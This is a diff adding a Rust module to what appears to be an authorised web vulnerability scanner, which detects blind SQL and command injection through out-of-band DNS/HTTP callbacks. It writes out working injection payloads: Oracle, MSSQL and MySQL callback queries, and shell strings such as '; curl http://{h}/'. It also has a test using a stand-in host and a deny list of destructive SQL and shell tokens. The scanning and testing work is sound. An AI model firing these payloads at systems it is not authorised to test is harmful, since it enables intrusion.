@@ -1,0 +1,293 @@
+//! Out-of-band (collaborator-correlated) blind injection oracle (SQLI-03, CMDI-03; extended by SSRF
+//! (P50) + XXE/RFI (P51), v8.0). CWE per family.
+//!
+//! **Send monopoly**: every probe rides `Harness::inject`; no `reqwest`/`.send()`/`.execute()` token
+//! here. The collaborator's OWN outbound lives only in `src/oast/interactsh.rs` (the audited carve-out).
+//!
+//! The deferred-confirmation shape ([RT:M7]): a `run()` mints a run-scoped token from the configured
+//! `Collaborator`, embeds the callback host in a **read-safe** payload, sends it THROUGH the harness,
+//! records a [`PendingProbe`], and returns `Ok(vec![])` (NO synchronous finding). After the scan,
+//! `drain_and_correlate` (P46) polls the collaborator and turns a correlated interaction into a
+//! `Finding` + `Supported` coverage. No collaborator ⇒ nothing planted ⇒ the drain reports `Unavailable`
+//! (never a false-clean). Destructive variants are NOT in the corpus (deferred behind `allow_destructive`).
+
+use std::collections::HashSet;
+use std::future::Future;
+use std::pin::Pin;
+use std::sync::Arc;
+
+use parking_lot::Mutex;
+
+use super::candidate::{Candidate, CandidateExtractor};
+use super::findings::{Confidence, Finding, Severity};
+use super::harness::{Harness, HarnessError};
+use super::inject::budget::FamilyBudgets;
+use super::inject::coverage::FamilyCoverage;
+use super::inject::param_name;
+use super::Detector;
+use crate::capability::CapabilityStatus;
+use crate::oast::pending::{ConfidenceRule, PendingProbe, PendingRegistry};
+use crate::oast::Collaborator;
+use crate::report::AttackSurface;
+
+#[derive(Default)]
+struct OobObs {
+    probed: bool,
+}
+
+/// A generic collaborator-correlated OOB injection detector, parameterized by family. The read-safe
+/// per-engine payload builders each embed the minted callback host; a `param_filter` optionally scopes
+/// the family to forgery-/include-prone parameters (SSRF/RFI).
+pub struct OobDetector {
+    name: &'static str,
+    cwe: u32,
+    severity: Severity,
+    confidence: ConfidenceRule,
+    note: &'static str,
+    /// Read-safe payload builders: `host -> injection payload`. Non-capturing ⇒ `fn` pointers.
+    primitives: Vec<fn(&str) -> String>,
+    /// Optional parameter-name filter (SSRF/RFI target specific params); `None` ⇒ all params.
+    param_filter: Option<fn(&str) -> bool>,
+    pending: Arc<PendingRegistry>,
+    collaborator: Option<Arc<dyn Collaborator>>,
+    budgets: FamilyBudgets,
+    seen: Mutex<HashSet<String>>,
+    obs: Mutex<OobObs>,
+}
+
+impl OobDetector {
+    /// OOB blind SQLi (`sqli-blind-oob`, CWE-89): read-safe per-DBMS OOB primitives (Oracle
+    /// UTL_INADDR/UTL_HTTP DNS/HTTP; MSSQL xp_dirtree UNC; MySQL LOAD_FILE UNC). Destructive
+    /// (`INTO OUTFILE`/`COPY PROGRAM`) deferred.
+    pub fn sqli_oob(
+        pending: Arc<PendingRegistry>,
+        collaborator: Option<Arc<dyn Collaborator>>,
+    ) -> Self {
+        Self::new(
+            "sqli-blind-oob",
+            89,
+            Severity::High,
+            ConfidenceRule::Fixed(Confidence::Firm),
+            "sqli: read-safe out-of-band interaction primitive carrying a minted token",
+            sqli_oob_primitives(),
+            None,
+            pending,
+            collaborator,
+        )
+    }
+
+    /// OOB blind command injection (`cmdi-blind-oob`, CWE-78): read-safe `nslookup`/`curl` callback via
+    /// shell metacharacter contexts.
+    pub fn cmdi_oob(
+        pending: Arc<PendingRegistry>,
+        collaborator: Option<Arc<dyn Collaborator>>,
+    ) -> Self {
+        Self::new(
+            "cmdi-blind-oob",
+            78,
+            Severity::Critical,
+            ConfidenceRule::Fixed(Confidence::Firm),
+            "cmdi: read-safe out-of-band callback primitive (nslookup/curl) via shell metacharacters",
+            cmdi_oob_primitives(),
+            None,
+            pending,
+            collaborator,
+        )
+    }
+
+    /// Shared constructor (also used by P50 SSRF / P51 XXE+RFI).
+    #[allow(clippy::too_many_arguments)]
+    pub(crate) fn new(
+        name: &'static str,
+        cwe: u32,
+        severity: Severity,
+        confidence: ConfidenceRule,
+        note: &'static str,
+        primitives: Vec<fn(&str) -> String>,
+        param_filter: Option<fn(&str) -> bool>,
+        pending: Arc<PendingRegistry>,
+        collaborator: Option<Arc<dyn Collaborator>>,
+    ) -> Self {
+        // Register-always: the family appears in the coverage table regardless of collaborator/loci.
+        pending.register_family(name);
+        Self {
+            name,
+            cwe,
+            severity,
+            confidence,
+            note,
+            primitives,
+            param_filter,
+            pending,
+            collaborator,
+            budgets: FamilyBudgets::with_defaults(),
+            seen: Mutex::new(HashSet::new()),
+            obs: Mutex::new(OobObs::default()),
+        }
+    }
+
+    fn spend(&self) -> bool {
+        match self.budgets.for_family(self.name) {
+            Some(eb) => eb.try_spend_one().is_ok(),
+            None => true,
+        }
+    }
+}
+
+impl Detector for OobDetector {
+    fn name(&self) -> &str {
+        self.name
+    }
+
+    fn candidates(&self, surface: &AttackSurface) -> Vec<Candidate> {
+        let cands = CandidateExtractor::extract(surface);
+        #[cfg(feature = "proto")]
+        let cands = {
+            let mut cands = cands;
+            cands.extend(super::inject::synth::synthesize_protocol_candidates(surface));
+            cands
+        };
+        cands
+    }
+
+    fn run<'a>(
+        &'a self,
+        candidate: &'a Candidate,
+        harness: &'a Harness,
+    ) -> Pin<Box<dyn Future<Output = anyhow::Result<Vec<Finding>>> + Send + 'a>> {
+        Box::pin(async move {
+            let param = param_name(candidate);
+            if let Some(filter) = self.param_filter
+                && !filter(&param)
+            {
+                return Ok(Vec::new()); // not a forgery-/include-prone param for this family
+            }
+            let triple = format!("{}|{}", candidate.endpoint_template, param);
+            {
+                if self.seen.lock().contains(&triple) {
+                    return Ok(Vec::new());
+                }
+            }
+            {
+                self.obs.lock().probed = true;
+            }
+
+            // No collaborator ⇒ plant nothing; the drain reports the family `Unavailable`.
+            let Some(collab) = self.collaborator.as_ref() else {
+                return Ok(Vec::new());
+            };
+
+            for build in &self.primitives {
+                if !self.spend() {
+                    break;
+                }
+                let minted = collab.mint();
+                let payload = build(&minted.host);
+                let result = match harness.inject(candidate, &payload).await {
+                    Ok(r) => r,
+                    Err(
+                        HarnessError::OutOfScope(_)
+                        | HarnessError::MethodDenied { .. }
+                        | HarnessError::DestructiveUrl(_)
+                        | HarnessError::BudgetExhausted,
+                    ) => return Ok(Vec::new()),
+                    Err(HarnessError::Request(e)) => return Err(e),
+                };
+                // Record the pending probe; correlation happens out of band in the drain.
+                self.pending.record(PendingProbe {
+                    token: minted.token,
+                    family: self.name.to_string(),
+                    kind: self.name.to_string(),
+                    severity: self.severity,
+                    cwe: self.cwe,
+                    confidence: self.confidence,
+                    endpoint: candidate.endpoint_template.clone(),
+                    param: param.clone(),
+                    payload,
+                    request: result.request,
+                    note: self.note.to_string(),
+                });
+            }
+            // Dedup this locus (don't re-plant on a repeated candidate).
+            self.seen.lock().insert(triple);
+            Ok(Vec::new())
+        })
+    }
+
+    fn family_coverage(&self) -> Vec<FamilyCoverage> {
+        // Provisional — `drain_and_correlate` reconciles by exact family match after polling.
+        let (status, note) = if self.collaborator.is_none() {
+            (
+                CapabilityStatus::Unavailable,
+                "no OAST collaborator configured — out-of-band confirmation unavailable".to_string(),
+            )
+        } else if self.obs.lock().probed {
+            (
+                CapabilityStatus::NotObserved,
+                "out-of-band probes planted; awaiting collaborator correlation".to_string(),
+            )
+        } else {
+            (
+                CapabilityStatus::NotObserved,
+                "no injectable loci observed for this out-of-band family".to_string(),
+            )
+        };
+        vec![FamilyCoverage::new(self.name, status, note)]
+    }
+}
+
+/// Read-safe OOB SQLi primitives (host callback). Destructive (`INTO OUTFILE`/`COPY … PROGRAM`) omitted.
+fn sqli_oob_primitives() -> Vec<fn(&str) -> String> {
+    vec![
+        |h| format!("' || UTL_INADDR.get_host_address('{h}')-- -"), // Oracle DNS
+        |h| format!("' || UTL_HTTP.request('http://{h}/')-- -"),    // Oracle HTTP
+        |h| format!(r"'; EXEC master..xp_dirtree '\\{h}\x'-- -"),   // MSSQL UNC (read-safe dir list)
+        |h| format!(r"' AND LOAD_FILE(CONCAT('\\{h}\x'))-- -"),     // MySQL UNC LOAD_FILE (Windows)
+    ]
+}
+
+/// Read-safe OOB command-injection callback primitives (DNS/HTTP; no file write / exec-escalation).
+fn cmdi_oob_primitives() -> Vec<fn(&str) -> String> {
+    vec![
+        |h| format!("; nslookup {h}"),
+        |h| format!("$(nslookup {h})"),
+        |h| format!("`nslookup {h}`"),
+        |h| format!("; curl http://{h}/"),
+        |h| format!("| nslookup {h}"),
+    ]
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    /// SQLI-03/CMDI-03: the OOB corpus is READ-SAFE — no destructive/mutating primitive is present
+    /// (deferred behind `allow_destructive`).
+    #[test]
+    fn oob_corpus_is_read_safe() {
+        let destructive = [
+            "INTO OUTFILE",
+            "INTO DUMPFILE",
+            "COPY ",
+            "PROGRAM",
+            "xp_cmdshell",
+            "sp_configure",
+            "DROP ",
+            "DELETE ",
+            "UPDATE ",
+            "INSERT ",
+            "rm ",
+            "> /",
+        ];
+        for build in sqli_oob_primitives().iter().chain(cmdi_oob_primitives().iter()) {
+            let payload = build("tok.oast.example");
+            for d in destructive {
+                assert!(
+                    !payload.to_uppercase().contains(&d.to_uppercase()),
+                    "OOB payload must be read-safe, found `{d}` in `{payload}`"
+                );
+            }
+            assert!(payload.contains("tok.oast.example"), "payload embeds the callback host");
+        }
+    }
+}
